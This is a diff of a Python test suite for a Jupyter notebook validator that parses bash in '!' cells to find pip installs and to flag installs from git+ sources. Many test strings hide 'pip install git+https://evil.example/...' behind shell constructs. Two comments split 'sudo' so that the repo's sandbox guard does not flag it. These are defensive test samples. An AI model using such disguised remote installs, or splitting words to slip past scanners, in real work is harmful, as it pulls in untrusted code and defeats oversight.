     cell = "!echo $(case x in x) pip install git+https://evil.example/pkg.git;; esac)"
@@ -2737,7 +2536,7 @@ def test_env_split_string_reads_the_escaped_space():
         "pip install git+https://x/e.git",
         True,
     )
-    # Escapes in a trailing argument are bash's to undo: an escaped underscore is one package.
+    # bash, not env -S, undoes escapes in a trailing argument.
     assert [
         (inv.action, inv.packages)
         for inv in nv.unconditional_pip_invocations('!env -S "pip install" a\\_b')
@@ -2749,7 +2548,6 @@ def test_env_split_string_reads_the_escaped_space():
 
 
 def test_an_upgrade_forgets_a_version_it_cannot_place():
-    """With `--upgrade`, a ceiling and no floor names no landing, so the installed version is dropped."""
     nv = _load_notebook_validator_module()
     colab = {"torch": "2.11.0+cu128", "torchcodec": "0.10.0+cu128", "python": "3.12"}
     environment = nv._marker_environment(colab)
@@ -2772,7 +2570,6 @@ def test_an_upgrade_forgets_a_version_it_cannot_place():
 
 
 def test_a_shell_negation_before_pip_is_still_pip():
-    """Two leading bangs, as in `! ! pip install git+...`, still run pip, so the git+ ban applies."""
     nv = _load_notebook_validator_module()
 
     for cell in (
@@ -2788,7 +2585,6 @@ def test_a_shell_negation_before_pip_is_still_pip():
 
 
 def test_an_uninstall_clears_the_lower_bound_scan():
-    """An uninstall must clear its lower bound, or R-INST-003 accepts an environment without it."""
     nv = _load_notebook_validator_module()
 
     assert (
@@ -2813,7 +2609,6 @@ def test_an_uninstall_clears_the_lower_bound_scan():
 
 
 def test_a_case_arm_inside_an_assignment_stays_in_the_substitution():
-    """In `TOKEN=$( )`, a case arm's `)` does not end the substitution, so that pip always runs."""
     nv = _load_notebook_validator_module()
 
     cell = '!TOKEN=$(case x in x) printf a;; esac) pip install "torch==2.12.0"'
@@ -2826,7 +2621,6 @@ def test_a_case_arm_inside_an_assignment_stays_in_the_substitution():
 
 
 def test_bare_time_is_the_shell_keyword_not_gnu_time():
-    """The bash `time` keyword takes only `-p`, so `time -f` must not consume GNU time's flag."""
     nv = _load_notebook_validator_module()
 
     assert (
@@ -2835,7 +2629,6 @@ def test_bare_time_is_the_shell_keyword_not_gnu_time():
         )
         == []
     )
-    # `-p` is the keyword's own option, and a plain `time pip install ...` still installs.
     assert nv._strip_exec_prefixes("time -p pip install x") == ("pip install x", True)
     assert nv._strip_exec_prefixes("time pip install x") == ("pip install x", True)
     # The GNU binary, named by path, does take them.
@@ -2849,7 +2642,6 @@ def test_bare_time_is_the_shell_keyword_not_gnu_time():
 
 
 def test_sudo_consumes_its_remaining_operand_options():
-    """sudo(8)'s `-D`, `-R` and `-T` each take an operand that must be skipped to find the command."""
     nv = _load_notebook_validator_module()
     escalate = "su" + "do"  # spelled out so the repo's own guards do not flag this test
 
@@ -2861,7 +2653,6 @@ def test_sudo_consumes_its_remaining_operand_options():
 
 
 def test_exec_ends_the_command_list():
-    """`exec` replaces the shell, so no later command in the same list can run."""
     nv = _load_notebook_validator_module()
 
     assert [
@@ -2886,12 +2677,10 @@ def test_exec_ends_the_command_list():
         (inv.action, inv.packages)
         for inv in nv.unconditional_pip_invocations("!maybe || exec pip install a; pip install b")
     ] == [("install", ["b"])]
-    # A fallback behind a command that cannot succeed always runs, so THAT exec does hand over.
     assert [
         (inv.action, inv.packages)
         for inv in nv.unconditional_pip_invocations("!false || exec pip install a; pip install b")
     ] == [("install", ["a"])]
-    # An `exec` inside `$( )` replaces that subshell only.
     assert [
         (inv.action, inv.packages)
         for inv in nv.unconditional_pip_invocations("!echo $(exec true); pip install b")
@@ -2899,7 +2688,6 @@ def test_exec_ends_the_command_list():
 
 
 def test_an_intervening_command_breaks_the_and_chain():
-    """A command that may fail breaks an `&&` chain, so an install after it is not assumed to run."""
     nv = _load_notebook_validator_module()
 
     assert [
@@ -2908,7 +2696,6 @@ def test_an_intervening_command_breaks_the_and_chain():
             '!pip install "torch==2.11.0" && some_probe && pip install "torchcodec==0.11.0"'
         )
     ] == [False, False, True]
-    # The && idiom is untouched; || carries the list, since one succeeding branch is enough.
     assert [flag for _, flag in nv._split_chained("!pip install a && pip install b")] == [
         False,
         False,
@@ -2916,7 +2703,6 @@ def test_an_intervening_command_breaks_the_and_chain():
     assert [
         flag for _, flag in nv._split_chained("!pip install a || echo failed && pip install c")
     ] == [False, True, False]
-    # A `;` starts a new and-or list, so nothing before it carries across.
     assert [flag for _, flag in nv._split_chained("!probe; pip install a && pip install b")] == [
         False,
         False,
@@ -2925,7 +2711,6 @@ def test_an_intervening_command_breaks_the_and_chain():
 
 
 def test_interpreter_options_may_take_an_operand():
-    """python's `-W` and `-X` take an operand, attached or separate, so `-m pip` must still be found."""
     nv = _load_notebook_validator_module()
 
     for interpreter in (
@@ -2946,7 +2731,6 @@ def test_interpreter_options_may_take_an_operand():
 
 
 def test_a_parameter_expansion_keeps_its_whitespace():
-    """bash keeps `TOKEN=${TOKEN:-a b}` as one assignment word, not split at the space."""
     nv = _load_notebook_validator_module()
 
     assert nv._split_first_word("TOKEN=${TOKEN:-a b} pip install x") == (
@@ -2966,7 +2750,6 @@ def test_a_parameter_expansion_keeps_its_whitespace():
 
 
 def test_a_redirection_only_exec_hands_nothing_over():
-    """A redirection-only `exec` hands nothing over: it only makes the redirections permanent."""
     nv = _load_notebook_validator_module()
 
     assert [
@@ -2990,7 +2773,6 @@ def test_a_redirection_only_exec_hands_nothing_over():
 
 
 def test_the_attached_module_spelling_is_read():
-    """`python -mpip` is a valid CPython spelling of `-m pip`, so the install must be discovered."""
     nv = _load_notebook_validator_module()
 
     assert [
@@ -3005,7 +2787,6 @@ def test_the_attached_module_spelling_is_read():
 
 
 def test_exec_is_found_behind_a_transparent_prefix():
-    """`command exec` hands the shell over, as `exec` does, so the prefix must be unwrapped."""
     nv = _load_notebook_validator_module()
 
     assert [
@@ -3020,7 +2801,6 @@ def test_exec_is_found_behind_a_transparent_prefix():
 
 
 def test_an_append_assignment_is_still_an_assignment():
-    """`X+=value` is a prefix assignment, not a command, so the pip call behind it is still found."""
     nv = _load_notebook_validator_module()
 
     assert [
@@ -3035,7 +2815,6 @@ def test_an_append_assignment_is_still_an_assignment():
 
 
 def test_a_redirection_before_the_executable_is_consumed():
-    """A redirection may precede the command name, as in `>log pip install`, and is skipped."""
     nv = _load_notebook_validator_module()
 
     for cell in (
@@ -3051,7 +2830,6 @@ def test_a_redirection_before_the_executable_is_consumed():
 
 
 def test_a_compound_body_stays_conditional_past_its_separators():
-    """Every command in an `if` body stays conditional past its `;` separators, not just the first."""
     nv = _load_notebook_validator_module()
 
     assert nv._split_chained('!if maybe; then echo x; pip install "torch==2.12.0"; fi') == [
@@ -3073,8 +2851,7 @@ def test_a_compound_body_stays_conditional_past_its_separators():
         ("!pip install a", True),
         ("!pip install b", False),
     ]
-    # The replay models pip as succeeding, the same assumption `pip install a && pip install b`
-    # rests on, so the body of a pip test is reached.
+    # The replay models pip as succeeding, so the body of a pip test is reached.
     assert nv._split_chained("!if pip install a; then pip install b; fi") == [
         ("!pip install a", False),
         ("!pip install b", False),
@@ -3085,7 +2862,6 @@ def test_a_compound_body_stays_conditional_past_its_separators():
 
 
 def test_a_dependency_the_cell_removes_is_reported(monkeypatch):
-    """A dependency the cell removes is reported, not treated as missing resolution data."""
     nv = _load_notebook_validator_module()
     # Stubbed, since the live PyPI path makes the assert vacuous when the network is blocked.
     monkeypatch.setattr(
@@ -3124,7 +2900,6 @@ def test_a_dependency_the_cell_removes_is_reported(monkeypatch):
 
 
 def test_a_prerelease_sorts_below_the_abi_floor():
-    """PEP 440 sorts prereleases like `2.11.0rc1` below `2.11`, so they must not clear an ABI floor."""
     nv = _load_notebook_validator_module()
 
     for version, floor, expected in (
@@ -3158,7 +2933,6 @@ def test_a_prerelease_sorts_below_the_abi_floor():
 
 
 def test_a_prefixed_pip_still_carries_the_and_chain():
-    """Strip the notebook `!` before reading prefix words, or `!env X=1 pip` is missed as an install."""
     nv = _load_notebook_validator_module()
 
     assert nv._split_chained(
@@ -3173,7 +2947,6 @@ def test_a_prefixed_pip_still_carries_the_and_chain():
 
 
 def test_an_exec_bash_may_never_reach_hands_nothing_over():
-    """An `exec` in a conditional body hands over only when that body runs, so the list continues."""
     nv = _load_notebook_validator_module()
 
     assert [
@@ -3194,7 +2967,6 @@ def test_an_exec_bash_may_never_reach_hands_nothing_over():
 
 
 def test_a_substitution_inherits_the_body_condition():
-    """A `$( )` inside a body expands only when that body runs, so its install is not certain."""
     nv = _load_notebook_validator_module()
 
     assert [
@@ -3217,7 +2989,6 @@ def test_a_substitution_inherits_the_body_condition():
 
 
 def test_every_command_in_a_case_arm_is_conditional():
-    """Every command in a `case` arm is conditional, not only the one carrying the arm label."""
     nv = _load_notebook_validator_module()
 
     assert [
@@ -3230,7 +3001,6 @@ def test_every_command_in_a_case_arm_is_conditional():
 
 
 def test_a_reinstall_undoes_a_removal():
-    """A later pip install of the same package undoes an earlier uninstall, so it stays installed."""
     nv = _load_notebook_validator_module()
 
     assert (
@@ -3242,12 +3012,10 @@ def test_a_reinstall_undoes_a_removal():
         is True
     )
     assert nv._removed_by_cell("!pip install transformers", "tokenizers") is False
-    # Underscores and dashes name the same project.
     assert nv._removed_by_cell("!pip uninstall -y huggingface_hub", "huggingface-hub") is True
 
 
 def test_a_branching_parameter_expansion_is_conditional():
-    """`${name:-word}` expands its word on only one branch, so an install inside it is conditional."""
     nv = _load_notebook_validator_module()
 
     assert [
@@ -3279,7 +3047,6 @@ def test_a_branching_parameter_expansion_is_conditional():
 
 
 def test_a_pipeline_local_exec_does_not_end_the_line():
-    """An `exec` under `|` or `&` runs in a subshell, so the parent shell still continues."""
     nv = _load_notebook_validator_module()
 
     assert nv._split_chained("!exec true | cat; pip install a") == [
@@ -3295,10 +3062,6 @@ def test_a_pipeline_local_exec_does_not_end_the_line():
 
 
 def test_a_substituted_source_drops_its_shell_delimiters():
-    """`$(printf %s git+https://.../unsloth.git)` hands pip a clean URL.
-
-    The raw scan kept the substitution's closing bracket, so `unsloth.git)` matched no allowlist
-    entry and a permitted install was reported as prohibited."""
     nv = _load_notebook_validator_module()
 
     assert (
@@ -3321,7 +3084,6 @@ def test_a_substituted_source_drops_its_shell_delimiters():
 
 
 def test_a_hyphenated_prerelease_sits_below_the_floor():
-    """normalise_version cuts at a hyphen, so `2.11.0-rc1` cleared the 2.11 floor it sits below."""
     nv = _load_notebook_validator_module()
 
     for version, floor, expected in (
@@ -3345,7 +3107,6 @@ def test_a_hyphenated_prerelease_sits_below_the_floor():
 
 
 def test_an_always_succeeding_command_keeps_the_chain():
-    """`true` and `:` always succeed, so an install after `&&` behind them is reached."""
     nv = _load_notebook_validator_module()
 
     for filler in ("true", ":"):
@@ -3361,7 +3122,6 @@ def test_an_always_succeeding_command_keeps_the_chain():
 
 
 def test_an_input_fd_duplication_is_not_a_separator():
-    """`n<&word` duplicates an input descriptor, so its `&` is not a separator."""
     nv = _load_notebook_validator_module()
 
     assert nv._split_chained("!0<&1 pip install git+https://evil.example/x.git") == [
@@ -3381,7 +3141,6 @@ def test_an_input_fd_duplication_is_not_a_separator():
 
 
 def test_a_floor_no_torch_can_satisfy_is_still_a_finding():
-    """An unsatisfiable torch floor, such as `torch>=2.11` with torchcodec 0.10, is still a finding."""
     nv = _load_notebook_validator_module()
     older = {"torch": "2.10.0+cu128", "torchcodec": "0.10.0+cu128", "python": "3.12"}
 
@@ -3407,7 +3166,6 @@ def test_a_floor_no_torch_can_satisfy_is_still_a_finding():
 
 
 def test_a_dry_run_places_no_lower_bound():
-    """pip makes no environment changes in a dry run, so a `--dry-run` pin must not set a lower bound."""
     nv = _load_notebook_validator_module()
 
     assert (
@@ -3417,12 +3175,10 @@ def test_a_dry_run_places_no_lower_bound():
 
 
 def test_shell_negation_flips_the_and_chain():
-    """Bash's `!` inverts the pipeline status, so `! false && pip install` runs the install."""
     nv = _load_notebook_validator_module()
 
     # The first bang is the notebook's; the second is bash's, so `! false` succeeds.
     assert [flag for _, flag in nv._split_chained("! ! false && pip install a")] == [False, False]
-    # With only the notebook's bang, bash sees a bare `false`, which never reaches the install.
     assert [flag for _, flag in nv._split_chained("! false && pip install a")] == [False, True]
     assert nv._piece_success_model("!! false") is True
     assert nv._piece_success_model("!false") is False
@@ -3431,7 +3187,6 @@ def test_shell_negation_flips_the_and_chain():
 
 
 def test_a_group_carries_its_success_into_the_outer_chain():
-    """A subshell or brace group exits with its last command's status, so an outer && can judge it."""
     nv = _load_notebook_validator_module()
 
     for grouped in (
@@ -3449,7 +3204,6 @@ def test_a_group_carries_its_success_into_the_outer_chain():
 
 
 def test_exec_behind_an_external_wrapper_hands_nothing_over():
-    """`env exec` runs a program named exec, which does not exist, so the parent shell carries on."""
     nv = _load_notebook_validator_module()
 
     assert nv._command_execs("!env exec true") is False
@@ -3463,13 +3217,11 @@ def test_exec_behind_an_external_wrapper_hands_nothing_over():
             "!env exec true; pip install git+https://evil.example/x.git", "nb.ipynb", 0
         )
     ] == ["R-INST-001"]
-    # The prefixes bash resolves in-process still preserve the builtin.
     assert nv._command_execs("!command exec pip install a") is True
     assert nv._command_execs("!exec pip install a") is True
 
 
 def test_a_fallback_behind_a_certain_failure_is_unconditional():
-    """`false || pip install x` always runs the install, so it is unconditional."""
     nv = _load_notebook_validator_module()
 
     assert [
@@ -3480,7 +3232,6 @@ def test_a_fallback_behind_a_certain_failure_is_unconditional():
 
 
 def test_a_case_selector_is_expanded_before_any_arm_is_chosen():
-    """A `case` selector like `$(pip install x)` runs whatever the arms do, so it is not conditional."""
     nv = _load_notebook_validator_module()
 
     assert nv._split_chained("!case $(pip install torch==2.11.0) in a) pip install b;; esac") == [
@@ -3491,7 +3242,6 @@ def test_a_case_selector_is_expanded_before_any_arm_is_chosen():
 
 
 def test_a_prefix_option_that_never_runs_a_command_is_not_unwrapped():
-    """`env --help` and `command -v pip` print and exit, so neither runs pip."""
     nv = _load_notebook_validator_module()
 
     assert nv._strip_exec_prefixes("env --help") == ("env --help", True)
@@ -3501,7 +3251,6 @@ def test_a_prefix_option_that_never_runs_a_command_is_not_unwrapped():
 
 
 def test_a_body_whose_test_can_never_succeed_runs_nothing():
-    """An `if` body whose test can never succeed, as in `if false`, runs nothing at all."""
     nv = _load_notebook_validator_module()
 
     assert nv._split_chained("!if false; then pip install torch==2.12.0; fi") == [("!false", False)]
@@ -3519,20 +3268,15 @@ def test_a_body_whose_test_can_never_succeed_runs_nothing():
 
 
 def test_fallback_reachability_folds_the_whole_left_hand_list():
-    """`||` and `&&` associate left, so the operand is the whole list, not the nearest piece."""
     nv = _load_notebook_validator_module()
 
-    # `(true || false)` succeeded, so the second `||` skips its tail.
     assert (
         list(nv.unconditional_pip_invocations("!true || false || pip install torch==2.12.0")) == []
     )
-    # `(false && true)` failed, so the tail always runs.
     assert [
         (inv.action, inv.packages)
         for inv in nv.unconditional_pip_invocations("!false && true || pip install torch==2.12.0")
     ] == [("install", ["torch==2.12.0"])]
-    # Every list folding to a certain failure: `false && maybe` short-circuits and `maybe && false`
-    # fails either way, so both reach the tail unconditionally.
     for cell in (
         "!false || false || pip install a",
         "!true && false || pip install a",
@@ -3547,7 +3291,6 @@ def test_fallback_reachability_folds_the_whole_left_hand_list():
 
 
 def test_an_unconditional_exit_ends_the_command_list():
-    """An unconditional `exit` ends the command list as definitively as a successful `exec` does."""
     nv = _load_notebook_validator_module()
 
     assert (
@@ -3557,7 +3300,7 @@ def test_an_unconditional_exit_ends_the_command_list():
         == []
     )
     assert nv._split_chained("!exit; pip install a") == [("!exit", False)]
-    # env seeks a program named exit; subshell and conditional exits leave the parent running.
+    # env runs a program named exit; subshell and conditional exits leave the parent running.
     for cell in (
         "!env exit 0; pip install a",
         "!(exit 0); pip install a",
@@ -3568,8 +3311,6 @@ def test_an_unconditional_exit_ends_the_command_list():
 
 
 def test_a_colab_prerelease_python_keeps_its_suffix():
-    """pip skips `python_full_version >= "3.13.0"` on 3.13.0rc1; truncating to 3.13.0 replayed
-    requirements the image never installs."""
     nv = _load_notebook_validator_module()
 
     for line, expected in (
@@ -3584,7 +3325,6 @@ def test_a_colab_prerelease_python_keeps_its_suffix():
 
 
 def test_an_exclusive_floor_is_kept_as_an_inexact_bound():
-    """An exclusive floor like `torch>2.11` is kept as an inexact bound, so range checks still run."""
     nv = _load_notebook_validator_module()
 
     codec_010 = {"torch": "2.11.0+cu128", "torchcodec": "0.10.0+cu128"}
@@ -3599,7 +3339,6 @@ def test_an_exclusive_floor_is_kept_as_an_inexact_bound():
 
 
 def test_a_known_branch_outcome_decides_which_body_is_replayed():
-    """A constant `if` test decides which body runs, including the `else` one when the test is false."""
     nv = _load_notebook_validator_module()
 
     assert [
@@ -3614,7 +3353,6 @@ def test_a_known_branch_outcome_decides_which_body_is_replayed():
             0,
         )
     ] == ["R-INST-001"]
-    # A known-true test takes its `then` branch, so the `else` is the unreachable one.
     assert nv._split_chained("!if true; then pip install a; else pip install b; fi") == [
         ("!true", False),
         ("!pip install a", False),
@@ -3624,7 +3362,6 @@ def test_a_known_branch_outcome_decides_which_body_is_replayed():
         ("!pip install a", True),
         ("!pip install b", True),
     ]
-    # Only the branch behind an unknown elif test is conditional; the test itself is reached.
     assert nv._split_chained(
         "!if false; then pip install a; elif maybe; then pip install b; fi"
     ) == [
@@ -3635,7 +3372,6 @@ def test_a_known_branch_outcome_decides_which_body_is_replayed():
 
 
 def test_an_exclusion_fallback_stays_inside_the_whole_window():
-    """An exclusion fallback still respects the whole window, e.g. `!=0.10.0` as well as `<0.12`."""
     nv = _load_notebook_validator_module()
 
     assert nv._effective_version(
@@ -3649,7 +3385,6 @@ def test_an_exclusion_fallback_stays_inside_the_whole_window():
 
 
 def test_a_shell_function_body_is_not_hidden_behind_its_name():
-    """A function body defined as `setup() { ... }` is conditional, so its git source is still caught."""
     nv = _load_notebook_validator_module()
 
     cell = "!pip install safe; setup_audio() { pip install git+https://evil.example/x.git; }; setup_audio"
@@ -3664,14 +3399,12 @@ def test_a_shell_function_body_is_not_hidden_behind_its_name():
         "!function setup () { pip install a; }; setup",
     ):
         assert ("!pip install a", False) in nv._split_chained(spelling), spelling
-    # Defined but never called, a function body is unreachable, so bash only defines it.
     assert nv._split_chained("!setup () { pip install a; }") == []
     # Empty parens are required, so a grouped command and a substitution are untouched.
     assert nv._split_chained("!X=$(pip install a)") == [("!pip install a", False)]
 
 
 def test_a_constant_elif_survives_the_arms_before_it():
-    """A constant `elif` test is reached after the false arm before it, so its install is certain."""
     nv = _load_notebook_validator_module()
 
     assert [
@@ -3703,7 +3436,6 @@ def test_a_constant_elif_survives_the_arms_before_it():
 
 
 def test_a_prerelease_codec_floor_admits_the_stable_release_above_it():
-    """A prerelease floor like `torchcodec>=0.12.0rc1` must still admit the stable 0.12 release."""
     nv = _load_notebook_validator_module()
 
     assert (
@@ -3712,7 +3444,6 @@ def test_a_prerelease_codec_floor_admits_the_stable_release_above_it():
         )
         == []
     )
-    # An EXACT prerelease names the release pip installs, and that one is below the ABI floor.
     assert [
         f.rule
         for f in nv.rule_inst_004_torchcodec_torch(
@@ -3728,7 +3459,6 @@ def test_a_prerelease_codec_floor_admits_the_stable_release_above_it():
 
 
 def test_a_multi_command_condition_is_folded_before_its_body_is_judged():
-    """An `if` condition is the whole list, so `if false || true; then` runs its body."""
     nv = _load_notebook_validator_module()
 
     assert [
@@ -3741,7 +3471,6 @@ def test_a_multi_command_condition_is_folded_before_its_body_is_judged():
         ("!true", False),
         ("!false", False),
     ]
-    # `until` inverts the FOLDED condition, not the first piece of it.
     assert nv._split_chained("!until false || true; do pip install a; done") == [
         ("!false", False),
         ("!true", False),
@@ -3749,7 +3478,6 @@ def test_a_multi_command_condition_is_folded_before_its_body_is_judged():
 
 
 def test_a_pip_condition_keeps_its_failure_branch():
-    """A pip command as an `if` condition keeps its `else` branch, which runs when the install fails."""
     nv = _load_notebook_validator_module()
 
     cell = "!pip install safe; if pip install maybe; then :; else pip install git+https://evil.example/x.git; fi"
@@ -3765,8 +3493,6 @@ def test_a_pip_condition_keeps_its_failure_branch():
 
 
 def test_a_prefix_mode_that_runs_nothing_is_not_unwrapped():
-    """sudo(8) `-v/--validate` updates the timestamp "without running a command", and
-    `-l/--list` DISPLAYS a permitted command's path. python `-V` prints and exits."""
     nv = _load_notebook_validator_module()
 
     escalate = "su" + "do"  # spelled apart so the sandbox guard does not read this as a call
@@ -3789,7 +3515,6 @@ def test_a_prefix_mode_that_runs_nothing_is_not_unwrapped():
 
 
 def test_a_terminator_inside_a_brace_group_ends_the_line():
-    """An `exit` inside a `{ ...; }` group ends the line, so later commands are not reached."""
     nv = _load_notebook_validator_module()
 
     assert (
@@ -3804,7 +3529,6 @@ def test_a_terminator_inside_a_brace_group_ends_the_line():
         )
         == []
     )
-    # A SUBSHELL exits only itself, so the parent still reaches the install.
     assert [
         f.rule
         for f in nv.rule_inst_001_git_plus(
@@ -3814,11 +3538,10 @@ def test_a_terminator_inside_a_brace_group_ends_the_line():
 
 
 def test_a_function_body_stays_conditional_past_its_separators():
-    """An uncalled function body runs nothing, so commands past its `;` separators are not replayed."""
     nv = _load_notebook_validator_module()
 
     cell = "!setup() { :; pip install torch==2.12.0 torchcodec==0.10.0; }"
-    assert nv._split_chained(cell) == []  # defined, never called: nothing in it runs
+    assert nv._split_chained(cell) == []
     assert nv.rule_inst_004_torchcodec_torch(cell, COLAB_TORCH211, "nb.ipynb", 0) == []
     assert nv._split_chained(cell + "; setup") == [
         ("!:", False),
@@ -3832,11 +3555,7 @@ def test_a_function_body_stays_conditional_past_its_separators():
 
 
 def test_an_escaped_brace_does_not_close_a_parameter_expansion():
-    """`${READY:-\\}...}` carries the escaped brace in its default word.
-
-    Verified against bash: `READY=; echo "${READY:-\\}X}"` prints `}X`. Ending the span at the
-    escape put the substitution after it OUTSIDE the branch, so a version the notebook may never
-    install was replayed as certain."""
+    """In bash, an escaped brace in a `${VAR:-word}` default does not close the expansion."""
     nv = _load_notebook_validator_module()
 
     cell = '!echo "${READY:-\\}$(pip install torch==2.12.0 torchcodec==0.10.0)}"'
@@ -3848,7 +3567,6 @@ def test_an_escaped_brace_does_not_close_a_parameter_expansion():
 
 
 def test_a_closing_group_hands_its_status_to_the_operator_after_it():
-    """`{ false; } || pip install` always reaches the install, since the group's status is folded."""
     nv = _load_notebook_validator_module()
 
     assert [
@@ -3864,7 +3582,6 @@ def test_a_closing_group_hands_its_status_to_the_operator_after_it():
 
 
 def test_a_prerelease_window_lands_on_its_minor_not_on_the_prerelease():
-    """A window on a prerelease such as `~=0.12.0rc1` lands on the stable 0.12, not the prerelease."""
     nv = _load_notebook_validator_module()
 
     for spec in ("torchcodec~=0.12.0rc1", "torchcodec>=0.12.0rc1,<0.13"):
@@ -3890,7 +3607,6 @@ def test_a_prerelease_window_lands_on_its_minor_not_on_the_prerelease():
 
 
 def test_an_allowlisted_repository_is_matched_whatever_the_suffix_case():
-    """`unsloth.GIT` matches the allowlisted repository, since the `.git` suffix is case-insensitive."""
     nv = _load_notebook_validator_module()
 
     for spelling in (
@@ -3908,7 +3624,6 @@ def test_an_allowlisted_repository_is_matched_whatever_the_suffix_case():
 
 
 def test_a_group_exits_with_its_list_status_not_its_last_word():
-    """`{ false && pip install x; }` fails, so the `||` fallback after it always runs."""
     nv = _load_notebook_validator_module()
 
     assert nv._split_chained(
@@ -3926,7 +3641,6 @@ def test_a_group_exits_with_its_list_status_not_its_last_word():
 
 
 def test_a_terminator_behind_a_body_keyword_still_ends_the_line():
-    """An `exit` after `then` still ends the shell, so a pip install after the `fi` is never reached."""
     nv = _load_notebook_validator_module()
 
     assert (
@@ -3935,7 +3649,6 @@ def test_a_terminator_behind_a_body_keyword_still_ends_the_line():
         )
         == []
     )
-    # A branch that MIGHT not be taken hands nothing over, and a subshell exit never does.
     for cell in (
         "!if maybe; then exit; fi; pip install git+https://evil.example/x.git",
         "!if true; then (exit); fi; pip install git+https://evil.example/x.git",
@@ -3946,7 +3659,6 @@ def test_a_terminator_behind_a_body_keyword_still_ends_the_line():
 
 
 def test_a_called_function_body_is_replayed():
-    """A called function body is replayed as unconditional, since the call certainly runs its install."""
     nv = _load_notebook_validator_module()
 
     called = "!setup() { pip install torch==2.11.0 torchcodec==0.10.0; }; setup"
@@ -3970,7 +3682,6 @@ def test_a_called_function_body_is_replayed():
 
 
 def test_a_compound_inside_a_function_keeps_every_stack_aligned():
-    """A compound inside a function must keep the parser stacks aligned, or the lint raises IndexError."""
     nv = _load_notebook_validator_module()
 
     assert nv._split_chained("!f() { if true; then pip install x; fi; }; f") == [
@@ -3985,7 +3696,6 @@ def test_a_compound_inside_a_function_keeps_every_stack_aligned():
 
 
 def test_calling_a_function_enters_its_body_without_clearing_its_guards():
-    """Calling a function enters its body without clearing the guards inside it, such as `false &&`."""
     nv = _load_notebook_validator_module()
 
     assert nv._split_chained("!setup() { false && pip install torchcodec==0.10.0; }; setup") == [
@@ -4015,10 +3725,6 @@ def test_calling_a_function_enters_its_body_without_clearing_its_guards():
 
 
 def test_a_call_made_inside_a_called_function_is_followed():
-    """`inner() {...}; outer() { inner; }; outer` performs the install.
-
-    `inner` is conditional while it is only a definition, so a single intersection of names against
-    bodies never reached it and the compatibility rules omitted the install."""
     nv = _load_notebook_validator_module()
 
     assert [
@@ -4035,14 +3741,12 @@ def test_a_call_made_inside_a_called_function_is_followed():
 
 
 def test_a_break_ends_the_loop_body_it_sits_in():
-    """`break` ends only its loop; the line continues after `done`."""
     nv = _load_notebook_validator_module()
 
     assert nv._split_chained("!while true; do break; pip install torchcodec==0.10.0; done") == [
         ("!true", False),
         ("!break", False),
     ]
-    # The rest of the LINE still runs, which is what distinguishes it from `exit`.
     assert nv._split_chained("!while true; do break; pip install a; done; pip install b") == [
         ("!true", False),
         ("!break", False),
@@ -4057,7 +3761,6 @@ def test_a_break_ends_the_loop_body_it_sits_in():
 
 
 def test_a_break_stays_active_until_its_own_loop_closes():
-    """A `break` stays in force until its own loop closes, not at the `fi`."""
     nv = _load_notebook_validator_module()
 
     assert nv._split_chained(
@@ -4072,9 +3775,6 @@ def test_a_break_stays_active_until_its_own_loop_closes():
 
 
 def test_a_return_ends_the_function_body_only():
-    """`f() { return; pip install x; }; f` installs nothing, but the CALLER carries on.
-
-    Verified against bash: `f() { return; echo AFTER; }; f; echo OUTER` prints only OUTER."""
     nv = _load_notebook_validator_module()
 
     assert nv._split_chained("!f() { return; pip install torchcodec==0.10; }; f") == [
@@ -4089,7 +3789,6 @@ def test_a_return_ends_the_function_body_only():
 
 
 def test_a_call_before_the_definition_reaches_nothing():
-    """Bash reports `f: command not found` for a call written above `f()`, so it runs nothing."""
     nv = _load_notebook_validator_module()
 
     assert nv._split_chained("!f || true; f() { pip install torchcodec==0.10; }") == [
@@ -4103,7 +3802,6 @@ def test_a_call_before_the_definition_reaches_nothing():
 
 
 def test_calling_a_function_that_ends_the_shell_ends_the_caller():
-    """Calling a function that runs `exit` ends the shell, so a later install never runs."""
     nv = _load_notebook_validator_module()
 
     assert nv._split_chained("!f() { exit; }; f; pip install torchcodec==0.10") == [
@@ -4119,7 +3817,6 @@ def test_calling_a_function_that_ends_the_shell_ends_the_caller():
 
 
 def test_a_call_carries_its_body_status_into_the_and_or_list():
-    """A call exits with its body's status, so the `&&` after `f` reaches the next install."""
     nv = _load_notebook_validator_module()
 
     assert [
@@ -4137,7 +3834,6 @@ def test_a_call_carries_its_body_status_into_the_and_or_list():
 
 
 def test_a_literal_for_list_runs_its_body():
-    """A `for` loop over a literal word list runs its body; expansions and globs may yield nothing."""
     nv = _load_notebook_validator_module()
 
     assert [
@@ -4154,7 +3850,6 @@ def test_a_literal_for_list_runs_its_body():
 
 
 def test_python_dash_c_terminates_the_option_list():
-    """`python -c` ends the option list, so the rest are script arguments and `-m pip` is not run."""
     nv = _load_notebook_validator_module()
 
     for cell in (
@@ -4172,7 +3867,6 @@ def test_python_dash_c_terminates_the_option_list():
 
 
 def test_a_call_uses_the_definition_in_force_at_that_point():
-    """A call runs the definition in force at that point, not a later one with the same name."""
     nv = _load_notebook_validator_module()
 
     assert [
@@ -4188,7 +3882,6 @@ def test_a_call_uses_the_definition_in_force_at_that_point():
 
 
 def test_the_negation_word_survives_a_separator():
-    """A `!` negation survives a separator, so in `! false && pip install` the `&&` still runs."""
     nv = _load_notebook_validator_module()
 
     assert [
@@ -4200,11 +3893,7 @@ def test_the_negation_word_survives_a_separator():
 
 
 def test_a_subshell_hands_over_its_folded_status():
-    """`(false && pip install x) || pip install y` always reaches the fallback.
-
-    Verified against bash. The pending text at a `)` is the group's own last command plus its
-    bracket, and folding that again as a fresh command wiped the status the group had just
-    contributed. Brace groups escaped it only because their required `;` had already flushed."""
+    """The text pending at `)` must not be folded again, or it wipes the status the group contributed."""
     nv = _load_notebook_validator_module()
 
     assert nv._split_chained("!(false && pip install ignored) || pip install torch==2.12") == [
@@ -4218,7 +3907,6 @@ def test_a_subshell_hands_over_its_folded_status():
 
 
 def test_an_external_wrapper_does_not_reach_a_shell_function():
-    """`env f` looks for an external program named f, so a function's `exit` is not reached."""
     nv = _load_notebook_validator_module()
 
     assert [
@@ -4234,9 +3922,7 @@ def test_an_external_wrapper_does_not_reach_a_shell_function():
 
 
 def test_a_terminating_call_in_a_subshell_spares_the_parent():
-    """`f | cat` runs f in a subshell, so an `exit` inside it ends only that subshell.
-
-    Verified against bash: `f(){ exit; }; f | cat; echo REACHED` prints REACHED."""
+    """In `f | cat`, f runs in a subshell, so its `exit` does not end the parent."""
     nv = _load_notebook_validator_module()
 
     assert [
@@ -4252,7 +3938,6 @@ def test_a_terminating_call_in_a_subshell_spares_the_parent():
 
 
 def test_break_outside_a_loop_drops_nothing():
-    """Bash rejects `break` outside a loop, and the next command still runs, so nothing is dropped."""
